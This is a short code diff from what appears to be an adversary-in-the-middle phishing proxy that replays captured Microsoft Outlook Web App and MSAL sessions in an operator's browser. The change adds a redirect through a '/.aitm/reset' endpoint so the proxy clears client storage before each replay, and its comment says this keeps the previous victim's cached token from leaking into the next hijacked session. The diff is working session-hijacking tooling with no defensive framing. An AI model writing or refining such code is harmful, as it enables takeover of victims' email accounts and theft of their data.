@@ -252,11 +252,15 @@ class LiveSessionStore {
     // boots, then go. A cold first contact makes the OWA/MSAL bootstrap lose the
     // race and drift to the marketing page; a warm connection makes the replay
     // deterministic. The warm request is a subresource, so the app does not run.
+    // Land on `/.aitm/reset` first (same origin as the app) so the proxy wipes
+    // this origin's client storage before the app boots - without it a reused
+    // operator profile reuses the previous victim's cached MSAL token.
+    const resetUrl = `${origin}/.aitm/reset?to=${encodeURIComponent(target)}`;
     const html = '<!doctype html><html><head><meta charset="utf-8"><title>Opening…</title>'
       + `<link rel="preconnect" href="${origin}" crossorigin>`
       + '</head><body><script>'
-      + `var T=${JSON.stringify(target)},d=false;`
-      + 'function go(){if(d)return;d=true;location.replace(T);}'
+      + `var T=${JSON.stringify(target)},R=${JSON.stringify(resetUrl)},d=false;`
+      + 'function go(){if(d)return;d=true;location.replace(R);}'
       + `try{fetch(T,{mode:'no-cors',cache:'no-store'}).then(go,go);}catch(e){go();}`
       + 'setTimeout(go,4000);'
       + '<\/script></body></html>';
